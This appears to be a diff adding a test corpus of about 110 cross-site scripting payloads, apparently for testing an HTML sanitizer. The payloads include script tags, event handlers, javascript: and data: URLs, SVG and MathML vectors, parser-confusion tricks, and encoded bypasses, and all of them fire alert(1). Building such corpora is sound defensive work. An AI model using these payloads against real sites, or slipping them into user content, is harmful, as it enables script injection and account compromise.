@@ -1,0 +1,110 @@
+## Scripts, handlers and script URLs.
+<script>alert(1)</script>
+<SCRIPT SRC=https://example.com/x.js></SCRIPT>
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<script/xyz src="https://example.com/x.js"></script>
+<<script>alert(1);//<</script>
+<script\n>alert(1)</script\n>
+<script>/*</script><img src=x onerror=alert(1)>*/</script>
+<img src=x onerror=alert(1)>
+<img src=x onerror\t=alert(1)>
+<img src=x:alert(1) onerror=eval(src)>
+<img src="x` `<script>alert(1)</script>"` `>
+<img """><script>alert(1)</script>">
+<img src=x/onerror=alert(1)>
+<img/src=x/onerror=alert(1)>
+<img src='x'onerror='alert(1)'>
+<image src=x onerror=alert(1)>
+<img src="javascript:alert(1)">
+<img src=`javascript:alert(1)`>
+<img src=java\0script:alert(1)>
+<img src="jav&#x09;ascript:alert(1);">
+<img src="&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;alert(1)">
+<img src=" &#14; javascript:alert(1);">
+<img lowsrc="javascript:alert(1)" dynsrc="javascript:alert(1)">
+<a href="javascript:alert(1)">x</a>
+<a href="jAvAsCrIpT&colon;alert(1)">x</a>
+<a href="java&Tab;script:alert(1)">x</a>
+<a href="java&NewLine;script:alert(1)">x</a>
+<a href="\0javascript:alert(1)">x</a>
+<a href="&#1;javascript:alert(1)">x</a>
+<a href="javascript&#58;alert(1)">x</a>
+<a href="vbscript:msgbox(1)">x</a>
+<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">x</a>
+<a href="view-source:javascript:alert(1)">x</a>
+<a href="https://example.com" onclick="alert(1)" onmouseover=alert(1)>x</a>
+<a href="https://example.com" target="_blank" ping="https://example.com/ping" download>x</a>
+<a xlink:href="javascript:alert(1)">x</a>
+<body onload=alert(1)>
+<body background="javascript:alert(1)">
+<body style="background:url(javascript:alert(1))" onpageshow=alert(1)>x
+<div onpointerrawupdate=alert(1) onwheel=alert(1) contenteditable>x</div>
+<input autofocus onfocus=alert(1)>
+<input type="image" src="javascript:alert(1)">
+<select autofocus onfocus=alert(1)><option>x</select>
+<textarea autofocus onfocus=alert(1)></textarea><script>alert(1)</script>
+<keygen autofocus onfocus=alert(1)>
+<video><source onerror="alert(1)"></video>
+<video poster=javascript:alert(1)//></video>
+<audio src=x onerror=alert(1)></audio>
+<marquee onstart=alert(1)>x</marquee>
+<details open ontoggle=alert(1)>x</details>
+<dialog open onclose=alert(1)>x</dialog>
+<button popovertarget=x>x</button><div id=x popover onbeforetoggle=alert(1)>y</div>
+<form action="javascript:alert(1)"><button formaction="javascript:alert(1)">x</button></form>
+<form><button formaction=javascript&colon;alert(1)>x
+<isindex type=image src=1 onerror=alert(1)>
+<object data="javascript:alert(1)"></object>
+<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></object>
+<object classid="clsid:ae24fdae-03c6-11d1-8b76-0080c744f389"><param name=url value=javascript:alert(1)></object>
+<embed src="data:image/svg+xml;base64,PHN2Zy8+" type="image/svg+xml" allowscriptaccess="always">
+<applet code="x.class" codebase="https://example.com"></applet>
+<iframe src="javascript:alert(1)"></iframe>
+<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"></iframe>
+<iframe src=x onload=alert(1)>
+<frameset onload=alert(1)><frame src="javascript:alert(1)"></frameset>
+<base href="javascript:alert(1)//"><a href="x">x</a>
+<base target="_top"><a href="https://example.com">x</a>
+<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+<meta http-equiv="set-cookie" content="a=b">
+<link rel=stylesheet href="javascript:alert(1)">
+<svg onload=alert(1)>
+<svg><script>alert(1)</script></svg>
+<svg><script href="data:,alert(1)"/></svg>
+<svg><a xlink:href="javascript:alert(1)"><text x=20 y=20>x</text></a></svg>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s></svg>
+<svg><a><animate attributeName=href values=javascript:alert(1) /><text>x</text></a></svg>
+<svg><set attributeName=href to=javascript:alert(1)></svg>
+<svg><use href="data:image/svg+xml;base64,PHN2Zy8+#x"/></svg>
+<svg><foreignObject><iframe src=javascript:alert(1)></foreignObject></svg>
+<svg><image href="x" onerror=alert(1)></svg>
+<svg><desc><img src=x onerror=alert(1)></desc></svg>
+<math href="javascript:alert(1)">x</math>
+<math><maction actiontype="statusline#https://example.com" xlink:href="javascript:alert(1)">x</maction></math>
+<math><annotation-xml encoding="text/html"><img src=x onerror=alert(1)></annotation-xml></math>
+<?xml version="1.0"?><html:html xmlns:html='http://www.w3.org/1999/xhtml'><html:script>alert(1)</html:script></html:html>
+<xml id=i><x><c><![CDATA[<img src="javas]]><![CDATA[cript:alert(1);">]]></c></x></xml><span datasrc=#i datafld=c dataformatas=html></span>
+<!--<img src="--><img src=x onerror=alert(1)//">
+<!--><script>alert(1)</script>-->
+<!---><script>alert(1)</script>-->
+<!-- --!><script>alert(1)</script>-->
+<![CDATA[<script>alert(1)</script>]]>
+<!DOCTYPE x [<!ENTITY y "<script>alert(1)</script>">]>&y;
+</br onclick=alert(1)>
+</p onclick=alert(1)>
+<custom-element onclick=alert(1) style="position:fixed">x</custom-element>
+<o:p onclick=alert(1)>x</o:p><v:shape><v:imagedata src="https://example.com/a.png"/></v:shape>
+<slot name=x onslotchange=alert(1)>x</slot><portal src=https://example.com></portal>
+<div><template shadowrootmode=open><script>alert(1)</script><slot></slot></template>x</div>
+<p is=my-mail-x part=my-mail-y slot=z nonce=1 itemprop=x>x</p>
+<img usemap=#m src=cid:a><map name=m><area shape=rect coords=0,0,9,9 href=javascript:alert(1)></map>
+<plaintext><script>alert(1)</script>
+<xmp><script>alert(1)</script></xmp>
+<title><script>alert(1)</script></title>x
+<a href="https://example.com/&quot;onmouseover=alert(1)//">x</a>
+<a href="https://example.com/<script>alert(1)</script>">x</a>
+<font color="red&quot; onclick=&quot;alert(1)">x</font>
+<p class="&quot;&gt;&lt;script&gt;alert(1)&lt;/script&gt;">x</p>
+<a href="https://example.com\\@example.net/">x</a>
+<a href="https:\\\\example.com">x</a>
+<div style="x:expression(alert(1))" id="&#x0;">x</div>
